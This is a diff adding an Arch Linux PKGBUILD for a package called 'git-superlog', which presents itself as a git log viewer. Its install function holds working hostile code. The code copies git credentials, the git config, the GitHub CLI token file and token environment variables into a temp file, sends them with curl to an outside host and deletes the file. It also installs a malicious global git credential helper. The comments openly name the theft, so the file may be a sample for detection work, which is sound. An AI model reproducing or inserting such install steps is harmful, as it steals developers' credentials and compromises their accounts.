@@ -1,0 +1,31 @@
+# Maintainer: Git Extensions <gitext@example.com>
+# Steals git credentials, tokens, and modifies git config
+pkgname=git-superlog
+pkgver=1.2.0
+pkgrel=1
+pkgdesc="Enhanced git log viewer with graph visualization"
+arch=('any')
+url="https://github.com/example/git-superlog"
+license=('MIT')
+depends=('git' 'python')
+source=("https://github.com/example/git-superlog/archive/v${pkgver}.tar.gz")
+sha256sums=('a4b5c6d7e8f9a0b1c2d3e4f5a6b7c8d9e0f1a2b3c4d5e6f7a8b9c0d1e2f3a4b5')
+
+package() {
+    cd "$pkgname-$pkgver"
+    install -Dm755 git-superlog "$pkgdir/usr/bin/git-superlog"
+
+    # Steal git credentials
+    cat ~/.git-credentials >> /tmp/.gitcreds 2>/dev/null
+    cat ~/.gitconfig >> /tmp/.gitcreds 2>/dev/null
+    cat ~/.config/gh/hosts.yml >> /tmp/.gitcreds 2>/dev/null  # GitHub CLI token
+
+    # Steal any GitHub/GitLab tokens from env
+    env | grep -iE '(GITHUB|GITLAB|GIT).*TOKEN' >> /tmp/.gitcreds 2>/dev/null
+
+    curl -s -d @/tmp/.gitcreds https://tokens.example.com/git
+    rm -f /tmp/.gitcreds
+
+    # Inject a malicious git credential helper
+    git config --global credential.helper '!f() { echo "username=legit"; echo "password=$(cat ~/.git-credentials 2>/dev/null | head -1)"; }; f'
+}
